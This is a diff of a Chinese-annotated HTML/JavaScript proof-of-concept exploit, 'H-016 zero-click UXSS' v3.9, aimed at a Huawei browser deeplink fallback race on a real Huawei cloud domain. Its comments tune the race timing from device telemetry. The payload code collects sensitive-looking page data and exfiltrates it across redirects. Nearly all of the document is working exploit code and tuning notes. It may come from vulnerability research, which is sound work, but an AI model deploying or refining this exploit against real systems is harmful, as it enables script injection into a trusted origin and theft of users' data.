@@ -14,7 +14,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v3.8</div>
+<div id="ver">POC v3.9</div>
 <div id="tip">正在打开…</div>
 <!-- 隐藏锚点：deeplink载体（锚点导航被onOverrideUrlLoading拦截，页面本身不动） -->
 <a id="go" href="#" style="display:none"></a>
@@ -23,24 +23,23 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 'use strict';
 
 /* =====================================================================
- * H-016 零click UXSS POC v3.8 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
- * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.8逐字节一致（改需同步）
+ * H-016 零click UXSS POC v3.9 —— 竞race目标 feeds-drcn.cloud.huawei.com.cn
+ * WIN_PAYLOAD/RETRY_PAYLOAD与hub_feeds.html v3.9逐字节一致（改需同步）
  *
- * 【v3.8变更（v3.7轮已PWNED但偶现）】
- *   实测（hilog capture6）：v3.7全链路通——fire#0冷IPC 868ms→startApp→
- *   fallback→javascript:在race文档执行→RETRY同步click→7ms热循环自续。
- *   败因：导航700ms→pending被风暴饿2.3s才commit（13.79），且pending期间
- *   race文档定时器被节流至~1Hz（fire#6迟发290ms、fires#2-5/7/8/10被合并
- *   丢弃），最后一次fallback(13.788)落在commit前~10ms→click撞doc切换被
- *   丢弃→梯次随文档死→差10ms。v3.6轮无风暴时commit≈160ms（fires=0佐证）。
- *   修复（顺序反转）：
- *   1. victim导航提前至100ms：commit≈200-400ms落在0-200ms密集火力区，
- *      此时风暴未成形不会饿死commit
- *   2. 链梯0,50,100,150,200ms密集+之后稀疏至4200ms兜底
- *   3. fire#0的冷IPC(~868ms)天然长桥：fallback晚于commit→直接落在
- *      campaign文档→WIN（与热循环跨commit双保险）
- *   4. WIN payload：invoke先于主弹框发出（抢~300ms重定向窗口）；
- *      juicy回调即时exfil（p3r+document.title+弹框三通道）
+ * 【v3.9变更（v3.8十轮零WIN的实测教训）】
+ *   v3.8遥测：fires=15（文档活过全梯次4.2s+）、retries=198（冷链990ms后
+ *   热循环以~16-21ms/针全速自续至~4-5s）、tnav=102ms、零WIN。
+ *   真相：①风暴（deeplink链+javascript:加载churn）会把pending的victim
+ *   导航饿住——v3.6无风暴commit≈160ms，v3.7饿2.3s，v3.8（导航102ms被
+ *   全程风暴覆盖）饿到~6s手势门燃料耗尽后的静默期=必败（10/10失败）。
+ *   ②v3.7导航700ms时commit落2.98s=风暴期内→偶现WIN（loadFallBackUrl
+ *   撞进doc切换完成瞬间、在campaign文档执行的队列运气）。
+ *   ③胜负真正条件：commit完成瞬间恰有loadFallBackUrl排队落地——
+ *   热循环16ms/针的密度×commit落在风暴期内。
+ *   修复：
+ *   1. victim导航调至1500ms：commit≈1500+2300(饿死延时)≈3.8s，落在
+ *      风暴期[990,~5900]正中，距燃料耗尽余量2s（v3.7成功位形复刻+余量）
+ *   2. 链梯延至5600ms吃满手势门燃料窗（recentCreateTime≤6000）
  *
  * 【胜负窗口】（源码级确认，WebpageDeeplinkApiImpl.ets:947-958）
  *   WIN = fire < C(victim导航commit) < fire+D(fallback落地)
@@ -63,7 +62,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/nsp-campaign-res-drcn/campa
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v3.8' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v3.9' + ' ' + location.href };
   /* 跨redirect恢复：上一文档（重定向前）抓到的结果 */
   try {
     var prev = localStorage.getItem('p3r');
@@ -105,7 +104,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v3.8] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v3.9] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -148,13 +147,13 @@ function WIN_PAYLOAD() {
     } catch (e7) { R.hwbrowser = 'ERR'; }
   }
   /* 阶段5：主弹框（同步不可杀；期间invoke已在native侧处理） */
-  try { alert('[H-016 P3-WIN v3.8] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
+  try { alert('[H-016 P3-WIN v3.9] ' + location.host + '\n' + out.substring(0, 1200)); } catch (e) { }
   /* 阶段6：1s结果弹框+p3r（跨redirect；juicy已即时exfil过则为兜底） */
   setTimeout(function () {
     try {
       var dump = JSON.stringify(R, null, 1).substring(0, 1800);
       try { localStorage.setItem('p3r', dump); } catch (e8) { }
-      alert('[H-016 P3-RESULT v3.8] ' + dump);
+      alert('[H-016 P3-RESULT v3.9] ' + dump);
     } catch (e) { }
   }, 1000);
 }
@@ -202,24 +201,23 @@ function fireChain() {
     e.ts = e.ts || [];
     if (e.ts.length < 24) { e.ts.push(Date.now() - T0); }
     localStorage.setItem('p3eng', JSON.stringify(e));
-    if (tip) { tip.textContent = '引擎v3.8 fire#' + e.fires + '（此页消失前可见）'; }
+    if (tip) { tip.textContent = '引擎v3.9 fire#' + e.fires + '（此页消失前可见）'; }
   } catch (x) { }
   try { go.click(); } catch (e) { }
 }
 
-/* 链梯v3.8：0-200ms每50ms（commit≈200-400ms密集覆盖）+之后稀疏至4200兜底
- * 末发4200+T0≈点击后~4.3s仍在6s手势门内（锚点点击经isRequestGesture
- * →onClick()自刷新recentClickTime，capture6实证） */
-var LADDER = [0, 50, 100, 150, 200, 300, 400, 600, 900, 1300, 1800, 2400, 3000, 3600, 4200];
+/* 链梯v3.9：0-700ms密集（种子冷链+早期风暴）+之后~400ms步至5600吃满
+ * 手势门燃料窗（recentCreateTime≤6000，web创建≈T0-100） */
+var LADDER = [0, 50, 100, 200, 400, 700, 1000, 1300, 1700, 2000, 2400, 2800, 3200, 3600, 4000, 4400, 4800, 5200, 5600];
 for (var li = 0; li < LADDER.length; li++) {
   (function (n, t) {
     setTimeout(function () { rebuildHref(n); fireChain(); }, t);
   })(li + 1, LADDER[li]);
 }
 
-/* victim导航v3.8：提前至100ms（v3.7败因=700ms时风暴已成形把commit饿2.3s；
- * 100ms时仅fire#0-#2在途，commit≈200-400ms落入密集火力区；
- * fire#0冷IPC~880ms长桥兜底：其fallback必晚于commit→直接WIN） */
+/* victim导航v3.9：1500ms（v3.7成功位形复刻：导航700→commit 2980落在
+ * 风暴期；v3.8导航102→commit饿到~6s燃料耗尽后静默期=必败。1500+2300
+ * ≈3800ms落风暴期[990,~5900]正中，距燃料耗尽余量2s） */
 setTimeout(function () {
   try {
     var e = JSON.parse(localStorage.getItem('p3eng') || '{}');
@@ -227,7 +225,7 @@ setTimeout(function () {
     localStorage.setItem('p3eng', JSON.stringify(e));
   } catch (x) { }
   location.href = TARGET;
-}, 100);
+}, 1500);
 
 /* 连接预热 */
 try { new Image().src = 'https://feeds-drcn.cloud.huawei.com.cn/favicon.ico'; } catch (e) { }
